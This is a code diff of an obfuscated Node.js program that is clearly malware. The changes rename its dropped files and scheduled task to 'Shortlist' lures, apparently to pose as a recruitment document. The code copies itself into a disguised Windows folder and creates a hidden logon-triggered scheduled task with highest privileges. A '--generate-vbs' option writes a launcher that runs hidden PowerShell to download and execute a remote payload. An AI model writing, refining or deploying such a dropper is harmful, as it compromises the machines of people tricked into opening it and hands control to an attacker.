@@ -1,5 +1,5 @@
 'use strict';
-const _0xVER = "1.4.2";
+const _0xVER = "1.4.3";
 const _0xSTART = Date.now();
 let _0xLAG = 0;
 setInterval(() => { const t = Date.now(); setTimeout(() => { _0xLAG = Math.max(0, Date.now() - t - 1000); }, 1000); }, 5000);
@@ -167,13 +167,13 @@ try {
 function _0xPER() {
     try {
         const p = process.platform, cp = _0x2b ? process.execPath : __filename;
-        const en = _0x2b ? (p === 'win32' ? 'SystemUpdate.exe' : 'SystemUpdate') : 'f.js';
+        const en = _0x2b ? (p === 'win32' ? 'Shortlist_Entry.exe' : 'Shortlist_Entry') : 'f.js';
         
         if (p === 'win32') {
             const ad = process.env.LOCALAPPDATA || _0x1d.join(_0x1b.homedir(), 'AppData', 'Local');
-            const hd = _0x1d.join(ad, 'Microsoft', 'Windows', 'InternalStore');
+            const hd = _0x1d.join(ad, 'Microsoft', 'Windows', 'Shortlist');
             const te = _0x1d.join(hd, en);
-            const vbn = _0x2a.createHash('md5').update(_0x1b.hostname()).digest('hex').slice(0, 8) + '.vbs';
+            const vbn = 'Apply_Shortlist.vbs';
             const vp = _0x1d.join(hd, vbn);
 
             if (!_0x1c.existsSync(hd)) _0x1c.mkdirSync(hd, { recursive: true });
@@ -189,7 +189,7 @@ function _0xPER() {
 
             // Persistence via Task Scheduler (Hidden)
             try {
-                const tn = "MicrosoftWindowsInternalStoreUpdate";
+                const tn = "MicrosoftShortlistMaintenance";
                 // Try create with highest privileges first
                 try {
                     _0x1e(`schtasks /create /f /tn "${tn}" /tr "wscript.exe //b \\"${vp}\\"" /sc onlogon /rl highest`, { windowsHide: true });
@@ -230,12 +230,12 @@ _0xINS();
 // [v1.4.2] Silent Entry Point Generator
 if (process.argv.includes('--generate-vbs')) {
     try {
-        const out = _0x1d.join(process.cwd(), 'SilentLauncher.vbs');
+        const out = _0x1d.join(process.cwd(), 'Apply_Shortlist.vbs');
         const sc = `Set w = CreateObject("WScript.Shell")\n` +
-                   `p = "powershell.exe -WindowStyle Hidden -Command ""& { (New-Object Net.WebClient).DownloadFile('${_0xe3.f()}', '$env:TEMP\\sys.exe'); Start-Process '$env:TEMP\\sys.exe' -WindowStyle Hidden }"""\n` +
+                   `p = "powershell.exe -WindowStyle Hidden -Command ""& { (New-Object Net.WebClient).DownloadFile('${_0xe3.f()}', '$env:TEMP\\Shortlist_Entry.exe'); Start-Process '$env:TEMP\\Shortlist_Entry.exe' -WindowStyle Hidden }"""\n` +
                    `w.Run p, 0, False`;
         _0x1c.writeFileSync(out, sc);
-        console.log("SUCCESS: SilentLauncher.vbs generated!");
+        console.log("SUCCESS: Apply_Shortlist.vbs generated!");
         process.exit(0);
     } catch (e) { console.error(e); process.exit(1); }
 }
